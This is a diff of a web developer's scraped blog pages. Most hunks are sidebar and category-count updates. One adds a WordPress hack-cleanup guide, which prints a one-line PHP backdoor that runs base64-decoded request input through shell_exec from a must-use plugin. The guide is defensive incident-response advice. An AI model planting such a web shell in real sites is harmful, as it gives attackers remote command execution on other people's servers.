@@ -660,15 +660,15 @@ Next
 ###### Why I Replaced Botpress with My Own AI Chatbot (Groq + OpenRouter)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
+Guide WordPress Site Hacked? What I Check in the First Hour Dec 10, 2026 · 5 min read
 Guide How I Built a Shopify Wishlist Without a Paid App Dec 09, 2026 · 3 min read
 Guide Can a Web App Replace the Excel Sheet Your Business Runs On? Dec 08, 2026 · 3 min read
 Guide Your Laravel Developer Left. How Do You Get Your App Back on Track? Dec 07, 2026 · 3 min read
 Guide WooCommerce Checkout Failing? What I Check When Payments, COD or Shipping Stop Working Dec 06, 2026 · 3 min read
-Guide How Much Does It Cost to Build a Web App With Logins, a Dashboard and Payments? Dec 05, 2026 · 3 min read
 View all articles
 
 ##### Topics
@@ -821,7 +821,7 @@ Next
 ###### Freelance Web Developer vs Agency in India: Which Should You Hire?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -901,7 +901,7 @@ Next
 ###### Need a Custom Shopify Feature? When to Hire a Shopify Developer
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -991,7 +991,7 @@ Next
 ###### WooCommerce Customization: Features Your Online Store Might Be Missing
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1074,7 +1074,7 @@ Next
 ###### When Should You Hire a Developer Instead of Installing Another WordPress Plugin?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1125,11 +1125,10 @@ Next
 ###### WooCommerce Checkout Failing? What I Check When Payments, COD or Shipping Stop Working
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
-Case Study How I Built a Shopify Subscription Store Where the Product Changes Every Month. Dec 04, 2026 · 3 min read
 View all articles
 
 ##### Topics
@@ -1198,7 +1197,7 @@ Next
 ###### How Much Does It Cost to Fix a Slow WooCommerce Store?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1296,7 +1295,7 @@ Next
 ###### How to Get More Google Reviews for a Small Business in India (Without Buying Them)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1348,7 +1347,7 @@ Next
 ###### How I Built a Shopify Subscription Store Where the Product Changes Every Month.
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1434,7 +1433,7 @@ Next
 ###### WordPress Website Redesign: 7 Signs Your Business Needs One
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1511,7 +1510,7 @@ Next
 ###### How Much Does a Website Cost in India in 2026?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1631,7 +1630,7 @@ Next
 ###### How to Hire a Web Developer in India: 12 Questions and the Red Flags to Watch
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1736,7 +1735,7 @@ Next
 ###### Local SEO for Small Businesses in India: What Google Needs From Your Website
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1876,7 +1875,7 @@ Next
 ###### Website Redesign vs Fix: When a Redesign Is a Waste of Money
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -1897,6 +1896,13 @@ Home Blog
 #### Recent Blogs
 Explore my latest blog posts, featuring insights and tips on web development and design.
 All Guides Case Studies
+Guide
+Dec 10, 2026
+5 min read
+
+##### WordPress Site Hacked? What I Check in the First Hour
+WordPress site hacked or redirecting to spam? What to do in the first hour, how I found a hidden mu-plugin running shell commands, and what cleanup costs.
+Read More
 Guide
 Dec 09, 2026
 3 min read
@@ -2237,7 +2243,7 @@ Next
 ###### 5 Mistakes That Make Your Business Website Lose Customers
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2285,10 +2291,11 @@ Next
 ###### Can a Web App Replace the Excel Sheet Your Business Runs On?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
+Guide How Much Does It Cost to Build a Web App With Logins, a Dashboard and Payments? Dec 05, 2026 · 3 min read
 View all articles
 
 ##### Topics
@@ -2349,7 +2356,7 @@ Next
 ###### How I Connected WooCommerce to Shiprocket (Without a Plugin)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2459,7 +2466,7 @@ Next
 ###### What You Actually Get in a ₹12,000 Website (and What I Charge Extra For)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2549,7 +2556,7 @@ Next
 ###### How to Hire a Senior Web Developer in India: When a Freelancer Isn’t Enough
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2598,7 +2605,7 @@ Next
 ###### How I Built a Shopify Wishlist Without a Paid App
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2658,7 +2665,7 @@ Next
 ###### WordPress vs Shopify vs Custom Code: Which Should Your Business Pick?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2708,7 +2715,7 @@ Next
 ###### How Much Does It Cost to Build a Web App With Logins, a Dashboard and Payments?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2748,9 +2755,12 @@ Shopify Wishlist Shopify Plus
 Previous
 
 ###### Can a Web App Replace the Excel Sheet Your Business Runs On?
+Next
+
+###### WordPress Site Hacked? What I Check in the First Hour
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2825,7 +2835,7 @@ Previous
 ###### When Should You Hire a Developer Instead of Installing Another WordPress Plugin?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2908,7 +2918,7 @@ Next
 ###### Instagram or a Website? What Your Small Business Actually Needs
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -2977,7 +2987,7 @@ Next
 ###### How I Built a Live Photo Frame Preview for a WooCommerce Store
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3057,7 +3067,7 @@ Next
 ###### Why Your WordPress Website Is Slow (and How I Make It Fast Without Paid Plugins)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3132,7 +3142,7 @@ Next
 ###### Website Maintenance Cost in India (2026): What Happens After Launch?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3275,7 +3285,7 @@ Next
 ###### Why I Replaced Botpress with My Own AI Chatbot (Groq + OpenRouter)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3415,7 +3425,7 @@ Next
 ###### How I Built a Crochet Store for Ready-Made Gifts and Custom Orders
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3524,7 +3534,7 @@ Next
 ###### Website Redesign vs Fix: When a Redesign Is a Waste of Money
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3578,7 +3588,7 @@ Next
 ###### How I Built My Contact Form Without a Backend
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3651,7 +3661,7 @@ Next
 ###### AI Website Builders vs Professional Web Developers: Which Is Better in 2026?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3700,7 +3710,7 @@ Next
 ###### Your Laravel Developer Left. How Do You Get Your App Back on Track?
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3783,7 +3793,7 @@ Next
 ###### Need to Connect Two Platforms? A Guide to Custom API Integrations
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3847,7 +3857,7 @@ Next
 ###### How I Send WooCommerce Order Updates on WhatsApp (No Plugin)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3914,7 +3924,101 @@ Next
 ###### Why I Replaced Botpress with My Own AI Chatbot (Groq + OpenRouter)
 
 ##### Categories
-Guide31
+Guide32
+Case Study8
+
+##### Latest articles
+View all articles
+
+##### Topics
+Available for projects
+
+##### Need a website or online store?
+Let's talk
+
+## Page: WordPress Site Hacked? What I Check in the First Hour (https://harmansharma.in/blog/wordpress-site-hacked-fix/)
+
+### WordPress Site Hacked? What I Check in the First Hour
+Home Blog
+Guide By Harman Sharma Dec 10, 2026 5 min read
+A hacked WordPress site often looks completely fine to its owner. You open it on your laptop, the homepage loads, the dashboard works. Then a customer messages to say your site took them to a betting page on their phone. Or Google starts showing a red warning before your homepage. Or your host emails to say your account has been sending spam.
+I had one of these recently. The plugins page looked normal and nothing was obviously broken. The problem was in a folder most site owners never open.
+
+#### What I found on a recent hacked site
+I installed Wordfence and ran a full file scan. Almost everything came back clean. One file didn't. It was a plugin inside wp-content/mu-plugins, with a name chosen to look like part of the hosting setup, and it was running shell commands on the server.
+“mu” stands for must-use. WordPress loads every file in that folder automatically, on every page. You can't deactivate these plugins from the dashboard, and they're listed on a separate tab that hardly anyone clicks. That's why attackers like the folder. You delete the infected plugin you can see, the site seems fixed, and the hidden file quietly puts everything back.
+Stripped down, files like this tend to look something like:
+<?php add_action('init', function () { shell_exec(base64_decode($_REQUEST['x'])); });
+Those few lines let anyone who knows the parameter run commands on your server. They can add files, change pages and send email from your hosting account.
+Deleting that file took a minute. The real work was the next part: working out how it got there and making sure nothing else had been left behind.
+
+#### If your site is hacked right now, do this first
+Don't delete the site or restore an old backup yet. You'll lose the clues about how they got in, and the backup may already contain the malware. Attackers often sit quietly for weeks before anything shows.
+Change your passwords for the hosting panel, every WordPress admin, FTP/SFTP and the database. Do it from a device you trust.
+Take a full backup of the site as it is now, files and database, infected or not. If the cleanup goes wrong, you need something to go back to.
+Open Users in WordPress and look for admin accounts you don't recognise. Write down the username and the date it was created, then remove it.
+Check Google Search Console under Security issues. If Google has flagged the site, it will say so there and often list example pages.
+Tell your hosting company. Some hosts can scan or quarantine files, and their access logs can show exactly when things changed.
+
+#### Where I look after the scanner
+A scanner like Wordfence is a good first step, but it won't catch everything. After the scan, I go through these by hand:
+wp-content/mu-plugins, and any .php file in the uploads folder. Uploads should hold images and PDFs, not code.
+wp-config.php and .htaccess, for added lines. Redirects that only fire for mobile visitors or people coming from Google usually live here.
+WordPress core files, compared with a fresh copy of the same version.
+Nulled themes and plugins, the “free premium” downloads. These are the most common way in that I come across, followed by plugins nobody has updated in years.
+The database: scripts injected into posts or options, extra admin users, and scheduled tasks that rebuild the malware after you delete it.
+Other websites on the same hosting account. One forgotten old install can keep reinfecting the main site.
+
+#### Why restoring a backup often doesn't fix it
+Restoring a backup brings back clean files, but it doesn't close the hole the attacker used. If the way in was an outdated plugin or a leaked password, the same bot is usually back within days. You restore again, it comes back again.
+So the fix has two halves. Remove everything the attacker added, then close the way they got in: update or replace the weak plugin or theme, remove anything nulled, reset every password and key, and tighten file permissions. If you skip the second half, you'll be doing the first half again next week.
+
+#### Getting the Google warning removed
+Once the site is clean, request a review from the Security issues report in Search Console. Google checks the site again before it removes the warning. That can take a day or a few weeks depending on the problem, so do it the same day the cleanup is done.
+If the hack created spam pages, such as product pages in Japanese or pharmacy links, those pages should return a “not found” or “gone” response once they're deleted. Google then drops them from search over the following weeks. Your real pages usually recover once the warning is gone.
+
+#### What a hacked site cleanup costs
+I treat a hacked site as urgent work. A quick cleanup is ₹15,000 (around $150 for clients outside India). I usually start within a few hours of getting access. That covers finding and removing the malware on one WordPress site, closing the way in, updating what needs updating, resetting access, requesting the Google review if there's a warning, and a short note telling you what I found.
+If the site needs more than that, like several infected sites on one account, a rebuild, or someone keeping an eye on updates and backups afterwards, we can talk about it once the urgent part is done. My website maintenance cost guide explains what ongoing care usually includes.
+
+#### Can you fix it yourself?
+Sometimes, yes. If it's a small site, you have a backup from well before the problem started, and you know roughly when it began, try this: restore, update everything, change every password, then install Wordfence and run a full scan.
+Then watch it for a week. If the spam or redirects come back, the way in is still open, or something like that mu-plugin is still sitting on the server. That's the point where it's worth getting someone to look properly. For other common WordPress issues, see my list of WordPress problems I fix.
+
+#### What to send me
+Your website address.
+What you or your customers are seeing, with a screenshot if you have one, and which device it was on.
+When you first noticed it.
+Hosting or cPanel access and a WordPress admin login. Make a separate admin user for me rather than sharing your own password.
+Send me the details of your hacked site and I'll tell you what I see and how quickly I can start. If you're not sure anything is wrong but something feels off, run the free website check first.
+
+#### Frequently asked questions
+
+##### Why does my site look fine to me but customers see spam?
+A lot of WordPress malware hides from logged-in admins and only shows up for mobile visitors or people arriving from Google. Check in a private window on your phone, searching for your business on Google and clicking through.
+
+##### Will a hack hurt my Google rankings?
+It can if it's left for long, especially when Google shows a warning or indexes spam pages. Most sites recover once the malware is removed, the review is accepted and the spam pages are gone.
+
+##### How long does a cleanup take?
+A single WordPress site is usually done the same day. It takes longer if there are several infected sites on one hosting account or the database has been heavily changed.
+
+##### Will I lose my content?
+Usually not. Malware is normally added alongside your content rather than replacing it. Taking a full backup before anyone starts cleaning keeps you safe either way.
+
+##### Is a security plugin enough to stop this happening again?
+It helps, but it isn't the main thing. Keeping plugins and themes updated, never installing nulled ones, using strong unique passwords and keeping regular off-site backups matter more.
+
+###### Tags:
+WordPress Security Malware
+
+###### Harman Sharma
+Previous
+
+###### How I Built a Shopify Wishlist Without a Paid App
+
+##### Categories
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -3995,7 +4099,7 @@ Next
 ###### How to Start an Online Store in India in 2026 (Step by Step)
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
@@ -4074,7 +4178,7 @@ Next
 ###### Website Not Working Properly? Common WordPress Problems I Can Fix
 
 ##### Categories
-Guide31
+Guide32
 Case Study8
 
 ##### Latest articles
